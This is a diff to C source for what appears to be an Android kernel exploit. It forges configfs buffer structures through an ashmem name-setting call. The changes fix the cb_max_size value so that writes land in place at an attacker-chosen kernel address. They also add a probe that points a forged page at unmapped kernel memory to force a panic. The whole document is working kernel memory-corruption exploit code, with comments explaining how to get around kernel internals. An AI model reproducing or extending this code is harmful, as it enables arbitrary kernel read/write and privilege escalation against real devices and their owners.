@@ -2508,7 +2508,11 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
   memset(blob, 0, sizeof(blob));
   put64(blob, CFG_BIN_BUFFER_OFF - ASHMEM_NAME_PREFIX_LEN, base);
   put32(blob, CFG_BIN_BUFFER_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, buffer_size);
-  put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  /* cb_max_size must cover ki_pos + count: configfs_bin_write_iter takes
+   * the fast in-place path only while pos + len <= cb_max_size; a smaller
+   * value sends the write down the vmalloc path, which REPLACES
+   * buffer->bin_buffer and the write never reaches the forged target. */
+  put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, buffer_size);
   errno = 0;
   int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
   int set_errno = errno;
@@ -2600,6 +2604,34 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
   }
 #endif
   return rd;
+}
+
+ssize_t configfs_panic_probe_read(int fd, void *data, size_t len) {
+  unsigned char blob[128];
+  /* GHOSTLOCK_PANIC_DEBUG only.  The forged configfs_buffer.page is a plain
+   * kernel char* and configfs_read_iter copies from page + ki_pos, so a
+   * page whose source VA falls in the unmapped hole just below PAGE_OFFSET
+   * (0xffffff8000000000 on this VA_BITS=40 build) forces an EL1 translation
+   * fault -> oops -> panic once panic_on_oops is armed. */
+  const uint64_t bad_source = 0xffffff0000000000ULL;
+  const uint64_t window = sizeof(uint64_t);
+  const off_t pos = (off_t)(ASHMEM_PREFIX_COUNT - window);
+  const uint64_t bad_page = bad_source - (uint64_t)pos;
+
+  memset(blob, 0, sizeof(blob));
+  memset(blob, 1, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN);
+  put64(blob, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN, bad_page);
+  put32(blob, CFG_NEEDS_READ_FILL_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  errno = 0;
+  int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
+  int set_errno = errno;
+  if (set_ret != 0) {
+    errno = set_errno;
+    return -1;
+  }
+
+  errno = 0;
+  return pread(fd, data, len, pos);
 }
 
 int is_direct_ptr(uintptr_t value) {
